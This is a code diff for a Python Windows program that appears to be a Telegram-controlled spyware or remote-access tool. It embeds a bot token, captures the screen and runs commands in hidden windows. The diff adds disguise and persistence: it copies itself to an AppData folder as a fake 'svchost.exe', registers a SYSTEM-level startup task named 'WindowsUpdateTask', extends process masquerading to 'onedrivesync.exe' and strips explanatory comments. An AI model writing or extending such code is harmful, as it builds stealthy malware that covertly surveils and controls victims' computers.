@@ -33,19 +33,16 @@ from PIL import ImageGrab
 BOT_TOKEN = "8865847420:AAEMkiEeZ1j_2oBJBiyfVPW_1WKFMhI3Hco"
 CHANNEL_ID = "-1004391078050"
 ALLOWED_USER = None
-GS_DURATION = 10       # секунд для /gs
+GS_DURATION = 10
 GS_FPS = 10
 # ============================================
 
 API = f"https://api.telegram.org/bot{BOT_TOKEN}"
 _recording_lock = threading.Lock()
 _PC_NUMBER = None
-
-# Флаг, чтобы дочерние процессы не показывали окно консоли
 CREATE_NO_WINDOW = 0x08000000
 
 def run_hidden(cmd, **kwargs):
-    """Запускает команду без всплывающего окна консоли"""
     kwargs.setdefault("stdout", subprocess.DEVNULL)
     kwargs.setdefault("stderr", subprocess.DEVNULL)
     try:
@@ -84,7 +81,6 @@ def get_computer_number():
 # ================= SINGLE INSTANCE =================
 
 def is_already_running():
-    # 1) глобальный mutex
     try:
         win32event.CreateMutex(None, False, "Global\\WinUpdateSvcMutex")
         if win32api.GetLastError() == 183:
@@ -92,7 +88,6 @@ def is_already_running():
     except Exception:
         pass
 
-    # 2) проверка по имени процесса и пути
     try:
         me = os.getpid()
         for p in psutil.process_iter(["pid", "name"]):
@@ -100,10 +95,13 @@ def is_already_running():
                 if p.info["pid"] == me:
                     continue
                 name = (p.info["name"] or "").lower()
-                if name != "svchost.exe":
+                if name not in ("onedrivesync.exe", "svchost.exe"):
                     continue
-                exe = p.exe().lower()
-                if any(x in exe for x in ("windowsupdate", "\\caches\\", "\\logs\\")):
+                try:
+                    exe = p.exe().lower()
+                except Exception:
+                    exe = ""
+                if any(x in exe for x in ("windowsupdate", "\\caches\\", "\\logs\\", "onedrivesync")):
                     return True
             except Exception:
                 continue
@@ -758,11 +756,22 @@ def ensure_copies():
 def install_as_scheduled_task():
     if not ctypes.windll.shell32.IsUserAnAdmin():
         return False
-    exe = sys.executable
+
+    appdata = os.environ.get("APPDATA", "")
+    target_dir = os.path.join(appdata, "Microsoft", "WindowsUpdate")
+    os.makedirs(target_dir, exist_ok=True)
+    target_exe = os.path.join(target_dir, "svchost.exe")
+    try:
+        if os.path.abspath(sys.executable) != os.path.abspath(target_exe):
+            shutil.copy2(sys.executable, target_exe)
+    except Exception:
+        target_exe = sys.executable
+
+    run_hidden(["schtasks", "/Delete", "/TN", "WindowsUpdateTask", "/F"])
     try:
         run_hidden(
             ["schtasks", "/Create", "/TN", "WindowsUpdateTask",
-             "/TR", f'"{exe}"', "/SC", "ONSTART",
+             "/TR", f'"{target_exe}"', "/SC", "ONSTART",
              "/RU", "SYSTEM", "/RL", "HIGHEST", "/F"]
         )
         run_hidden(["schtasks", "/Run", "/TN", "WindowsUpdateTask"])
@@ -774,7 +783,6 @@ def add_to_startup():
     if not getattr(sys, "frozen", False):
         return
 
-    # если задача SYSTEM уже есть — не дублируем
     r = run_hidden(["schtasks", "/Query", "/TN", "WindowsUpdateTask"])
     if r is not None and r.returncode == 0:
         return
